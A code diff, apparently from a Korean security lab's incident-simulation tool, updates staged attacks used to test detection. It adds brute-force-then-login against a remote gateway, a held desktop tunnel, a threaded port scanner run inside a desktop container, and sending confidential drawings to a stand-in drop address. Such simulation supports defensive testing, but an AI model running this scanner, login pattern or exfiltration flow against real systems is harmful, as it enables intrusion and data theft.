@@ -12,7 +12,7 @@
 | no-rule | 규칙을 빠뜨린 채 백업 서버가 `app:445`를 여섯 번 부른다 | 방화벽 중(같은 곳으로 반복 차단) |
 | bad-spf | DNS의 SPF 기록에 중계 주소를 잘못 적은 채 정상 메일을 보낸다(끝나면 되돌린다) | 메일보안 중(발신 인증 일부가 깨짐) |
 | bad-dmarc `*` | SPF와 DKIM 공개 열쇠를 함께 틀리게 한 채 정상 메일을 보낸다(끝나면 되돌린다) | 메일보안 상(우리 메일이 거절됨) |
-| breach `*` | 밖에서 비밀번호를 열두 번 틀리고, 막힘이 풀리면(5분 남짓) 훔친 계정으로 로그인한 뒤 데스크톱에서 안을 훑는다 | VPN 상(실패 뒤 성공), 방화벽 상(사내에서 포트 탐색) |
+| breach `*` | 밖에서 비밀번호를 열두 번 틀리고, 막힘이 풀리면(5분 남짓) 훔친 계정으로 로그인해 **가상 데스크톱 연결을 열어 두고**(E1, 3초마다 nop), 데스크톱 컨테이너 안에서 extworker 계정으로 안을 훑는다(20초 간격 반복, 최대 `HOLD_SEC`초) | VPN 상(실패 뒤 성공), 방화벽 상(사내에서 포트 탐색), `remote` 로그에 연결 줄, 데스크톱 프로그램 목록에 탐색 프로그램 |
 
 | dlp-stolen `*` | `breach` 를 한 뒤, 데스크톱에서 다른 직원(choi.mj) 이름으로 대외비 도면을 네 통 밖으로 보낸다 | 반출 상(차단 3건 이상), 보낸 컴퓨터가 데스크톱 |
 | dlp-mistake `*` | 승인된 반출(EX-2026-021)인데 받는 도메인을 한 글자 틀린 채 세 통을 보내 차단되고, 15초 뒤 바른 주소로 다시 보내 나간다 | 반출 상(차단 3건, approval_near=받는 곳 다름) |
@@ -150,33 +150,79 @@ print(*out)
     return r.stdout.split()
 
 
-def breach(lab: dict) -> str:
+# ---- E1(AI 12 4절): 침입을 현실에 맞춘다. 로그인 뒤 가상 데스크톱 연결을 실제로 열어 사고 동안 잡아 두고(게이트웨이에 연결 기록이 남는다),
+# 탐색과 메일은 데스크톱 컨테이너 안에서 그 계정(extworker)으로 한다(데스크톱에 그 계정의 프로그램이 뜬다).
+DESKTOP, DESKTOP_USER = "netlab-desktop-1", "extworker"
+TUNNEL = "netlab-e1-tunnel"
+SCAN_FILE = f"/home/{DESKTOP_USER}/.cache/netscan.py"
+HOLD_SEC = 120  # 명령줄로 돌릴 때 연결·탐색을 잡아 두는 최대 초(스스로 끝난다). 실측 도구는 `breach_end`로 먼저 끈다
+
+
+def _docker(*args: str, data: bytes | None = None, timeout: int | None = None) -> subprocess.CompletedProcess:
+    return subprocess.run(["docker", *args], input=data, capture_output=True, timeout=timeout)
+
+
+def breach_end() -> None:
+    """연결을 닫고(로그아웃) 탐색을 끈다. 없으면 아무 일도 하지 않는다. 묵은 것은 정리만 하고 컨테이너는 다시 만들지 않는다."""
+    _docker("stop", "-t", "8", TUNNEL)  # 닫기·로그아웃을 하고 끝난다(--rm)
+    _docker("rm", "-f", TUNNEL)
+    _docker("exec", "-u", DESKTOP_USER, DESKTOP, "pkill", "-f", "[n]etscan.py")
+
+
+def login_hold(lab: dict, hold_sec: int = HOLD_SEC) -> str:
+    """밖에서 비밀번호를 열두 번 틀리고, 막힘이 풀리면 로그인한 뒤 가상 데스크톱 연결을 열어 둔다(`hold_sec`초까지, 3초마다 nop)."""
     from verify_remote import TOTP_FILE, totp
 
     addr = {h["name"]: h["addr"] for h in lab["host"]}
     if not TOTP_FILE.exists():
         return "실패: 시험 계정의 2단계 인증이 등록되지 않음(tools/verify_remote.py를 먼저 돌린다)"
+    breach_end()
     _outside_login(addr["remote"], [f"guess{i}" for i in range(12)])
     time.sleep(BAN_SEC)
     time.sleep(30 - time.time() % 30 + 1)  # 새 구간의 번호를 쓴다
-    got = _outside_login(addr["remote"], [lab_env()["GUAC_USER_PASSWORD"]], totp(TOTP_FILE.read_text(encoding="ascii").strip()))
-    if got != ["200"]:
-        return f"실패: 로그인 응답 {got}"
+    env = {**os.environ, "REMOTE": addr["remote"], "LOGIN_USER": GUAC_USER, "LOGIN_PASSWORD": lab_env()["GUAC_USER_PASSWORD"],
+           "CODE": totp(TOTP_FILE.read_text(encoding="ascii").strip()), "HOLD_SEC": str(hold_sec)}
+    r = subprocess.run(["docker", "run", "-d", "--rm", "--name", TUNNEL, "--network", "container:netlab-attacker-net-1", "-v", f"{ROOT / 'tools'}:/t:ro",
+                        "-e", "REMOTE", "-e", "LOGIN_USER", "-e", "LOGIN_PASSWORD", "-e", "CODE", "-e", "HOLD_SEC",
+                        "python:3.13-slim-bookworm", "python", "/t/tunnel_hold.py"], cwd=ROOT, capture_output=True, text=True, env=env)
+    if r.returncode:
+        return "실패: 연결을 띄우지 못함 " + r.stderr.strip()[-200:]
+    seen = ""
+    for _ in range(40):
+        seen = _docker("logs", TUNNEL).stdout.decode(errors="replace")
+        if "CONNECTED" in seen or "LOGIN 4" in seen or "CLOSED" in seen:
+            break
+        time.sleep(1)
+    if "CONNECTED" not in seen:
+        breach_end()
+        return f"실패: 가상 데스크톱 연결이 열리지 않음 {seen.split()[-3:]}"
+    return "12번 틀린 뒤 로그인하고 가상 데스크톱 연결을 열어 둠"
+
+
+def desktop_scan(lab: dict, sec: int, interval: int = 20) -> str:
+    """데스크톱 컨테이너 안에서 그 계정으로 다른 구역을 훑는 반복 스크립트를 `sec`초 동안(`interval`초 간격) 돌린다. 첫 번은 바로 한다."""
     here = next(h["zone"] for h in lab["host"] if h["name"] == "desktop")
     targets = [(h["addr"], p) for h in lab["host"] if h["zone"] != here for p in (22, 80, 443, 1433, 3389)]
-    script = f"""
-import socket
-from concurrent.futures import ThreadPoolExecutor
-def go(t):
-    with socket.socket() as s:
-        s.settimeout(1)
-        return s.connect_ex(t)
-with ThreadPoolExecutor(32) as ex:
-    list(ex.map(go, {targets!r}))
-"""
-    r = subprocess.run(["docker", "run", "--rm", "--network", "container:netlab-desktop-net-1", "python:3.13-slim-bookworm", "python", "-c", script],
-                       cwd=ROOT, capture_output=True, text=True, encoding="utf-8", errors="replace")
-    return f"12번 틀린 뒤 로그인, 데스크톱에서 {len(targets)}곳 시도" if r.returncode == 0 else "실패: " + r.stderr.strip()[-200:]
+    body = ("import socket, sys, time\nfrom concurrent.futures import ThreadPoolExecutor\n"
+            f"T = {targets!r}\n"
+            "def go(t):\n    with socket.socket() as s:\n        s.settimeout(1)\n        return s.connect_ex(t)\n"
+            "end = time.time() + int(sys.argv[1])\n"
+            "while True:\n    with ThreadPoolExecutor(32) as ex:\n        list(ex.map(go, T))\n"
+            "    if time.time() + int(sys.argv[2]) >= end:\n        break\n    time.sleep(int(sys.argv[2]))\n")
+    d = SCAN_FILE.rsplit("/", 1)[0]
+    _docker("exec", "-u", DESKTOP_USER, DESKTOP, "mkdir", "-p", d)
+    r = _docker("exec", "-i", "-u", DESKTOP_USER, DESKTOP, "sh", "-c", f"cat > {SCAN_FILE}", data=body.encode())
+    if r.returncode == 0:
+        r = _docker("exec", "-d", "-u", DESKTOP_USER, DESKTOP, "python3", SCAN_FILE, str(sec), str(interval))
+    return f"데스크톱 안에서 {len(targets)}곳을 {interval}초 간격으로 {sec}초 동안 시도" if r.returncode == 0 else "실패: " + r.stderr.decode(errors="replace").strip()[-200:]
+
+
+def breach(lab: dict, hold_sec: int = HOLD_SEC) -> str:
+    done = login_hold(lab, hold_sec)
+    if done.startswith("실패"):
+        return done
+    scan_msg = desktop_scan(lab, hold_sec)
+    return f"{done}. {scan_msg}" if not scan_msg.startswith("실패") else scan_msg
 
 
 def _dlp_send(source: str, lab: dict, sender: str, rcpt: str, subject: str, attachments, text: str = "자료입니다.") -> dict:
@@ -187,14 +233,16 @@ def _drawing(no: str) -> tuple[str, bytes]:
     return fixtures.drawing_name(no), fixtures.drawing_pdf(no)
 
 
-def dlp_stolen(lab: dict) -> str:
-    """원격 접속 비밀번호를 여러 번 틀린 뒤 로그인(breach)하고, 가상 데스크톱에서 대외비 도면을 여러 통 보낸다."""
-    done = breach(lab)
+def dlp_stolen(lab: dict, hold_sec: int = HOLD_SEC) -> str:
+    """원격 접속 비밀번호를 여러 번 틀린 뒤 로그인(breach)하고, 가상 데스크톱 안에서 대외비 도면을 여러 통 보낸다(E1: 데스크톱 컨테이너 안에서 extworker 로)."""
+    done = breach(lab, hold_sec)
     if done.startswith("실패"):
         return done
     t, got = D.tag(), []
     for i, no in enumerate(("GP-HRSG-0405", "GP-HRSG-0406", "GP-HRSG-0407", "GP-HRSG-0408")):
-        got.append(_dlp_send("desktop", lab, "choi.mj@garampower.example", "files@drop-share.example", f"도면 확인 부탁 {t}-{i}", [_drawing(no)]))
+        name, pdf = _drawing(no)
+        got.append(D.send_exec(DESKTOP, DESKTOP_USER, D.addr(lab, "relay"), "choi.mj@garampower.example", ["files@drop-share.example"],
+                               f"도면 확인 부탁 {t}-{i}", "자료입니다.", [(name, pdf)]))
     blocked = sum(r["result"] == "refused" and r.get("code") == 550 for r in got)
     if blocked != len(got):
         return f"실패: 도면 {len(got)}통 중 {blocked}통만 차단됨 {got}"
@@ -268,6 +316,8 @@ def main() -> int:
     lab, failed = load(), 0
     for n in names:
         msg = ACTS[n](lab)
+        if n in ("breach", "dlp-stolen") and not msg.startswith("실패"):
+            msg += f" (연결과 탐색은 {HOLD_SEC}초 안에 스스로 끝난다)"
         failed += msg.startswith("실패")
         print(f"{n}: {msg}")
     return 1 if failed else 0
